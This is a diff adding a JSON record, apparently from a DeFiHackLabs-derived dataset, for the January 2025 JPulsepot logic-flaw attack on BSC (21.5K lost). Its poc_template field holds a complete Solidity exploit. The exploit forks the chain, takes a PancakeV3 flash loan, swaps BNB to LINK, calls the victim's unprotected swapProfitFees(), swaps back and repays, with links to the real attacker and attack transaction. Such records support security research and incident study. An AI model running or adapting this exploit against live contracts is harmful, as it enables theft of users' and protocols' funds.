@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20250110_jpulsepot",
+  "slug": "jpulsepot_logicflaw",
+  "vuln_type": "Logic Flaw",
+  "protocol_name": "JPulsepot",
+  "attack_date": "2025-01-10",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "JPulsepot - Logic Flaw - Lost: 21.5K - Lost: 21.5K",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.15;\n\nimport \"../basetest.sol\";\n\n// @KeyInfo - Total Lost : 21.5K\n// Attacker : https://bscscan.com/address/0xf1e73123594cb0f3655d40e4dd6bde41fa8806e8\n// Attack Contract : https://bscscan.com/address/0xe40ab156440804c3404bb80cbb6b47dddd3abfd7\n// Created Attack Contract: https://bscscan.com/address/0x818CD70bE0C9DEC3B0bc52eFAACEb06469Ce587F\n// Vulnerable Contract : https://bscscan.com/address/0x384b9fb6e42dab87f3023d87ea1575499a69998e\n// Attack Tx : https://bscscan.com/tx/0xd6ba15ecf3df9aaae37450df8f79233267af41535793ee1f69c565b50e28f7da\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x384b9fb6e42dab87f3023d87ea1575499a69998e#code\n\n// @Analysis\n// Post-mortem : \n// Twitter Guy : https://x.com/CertiKAlert/status/1877662352834793639\n// Hacking God : \npragma solidity ^0.8.0;\n\nimport \"../interface.sol\";\n\ninterface IFortuneWheel {\n    function swapProfitFees() external;\n}\n\ncontract JPulsepot is BaseTestWithBalanceLog {\n    uint256 blocknumToForkFrom = 45_640_245;\n    address internal constant PancakeV3Pool = 0x172fcD41E0913e95784454622d1c3724f546f849;\n    address internal constant BNB = 0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c;\n    address internal constant PancakeV2Router = 0x10ED43C718714eb63d5aA57B78B54704E256024E;\n    address internal constant LINK = 0xF8A0BF9cF54Bb92F17374d9e9A321E6a111a51bD;\n    address internal constant victim = 0x384b9fb6E42dab87F3023D87ea1575499A69998E;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        //Change this to the target token to get token balance of,Keep it address 0 if its ETH that is gotten at the end of the exploit\n        fundingToken = address(BNB);\n    }\n\n    function testExploit() public balanceLog {\n        //implement exploit code here\n        address recipient = address(this);\n        uint256 amount0 = 0;\n        uint256 amount1 = 4_300_000_000_000_000_000_000;\n        bytes memory data = abi.encode(amount1);\n        IPancakeV3Pool(PancakeV3Pool).flash(recipient, amount0, amount1, data);\n    }\n\n    function pancakeV3FlashCallback(uint256 fee0, uint256 fee1, bytes memory data) external {\n        uint256 amount = abi.decode(data, (uint256));\n\n        IERC20(BNB).approve(PancakeV2Router, type(uint256).max);\n\n        uint256 amountIn = amount;\n        uint256 amonutOutMin = 0;\n        address[] memory path = new address[](2);\n        path[0] = BNB;\n        path[1] = LINK;\n        address recipient = address(this);\n        uint256 deadline = block.timestamp;\n        IUniswapV2Router(payable(PancakeV2Router)).swapExactTokensForTokensSupportingFeeOnTransferTokens(amountIn, amonutOutMin, path, recipient, deadline);\n        \n        IFortuneWheel(victim).swapProfitFees();\n\n        IERC20(LINK).approve(PancakeV2Router, type(uint256).max);\n\n        amountIn = IERC20(LINK).balanceOf(address(this));\n        path[0] = LINK;\n        path[1] = BNB;\n        IUniswapV2Router(payable(PancakeV2Router)).swapExactTokensForTokensSupportingFeeOnTransferTokens(amountIn, 0, path, recipient, deadline);\n        IERC20(BNB).transfer(msg.sender, amount+fee1);\n    }\n\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2025-01/JPulsepot_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "21.5K"
+  }
+}
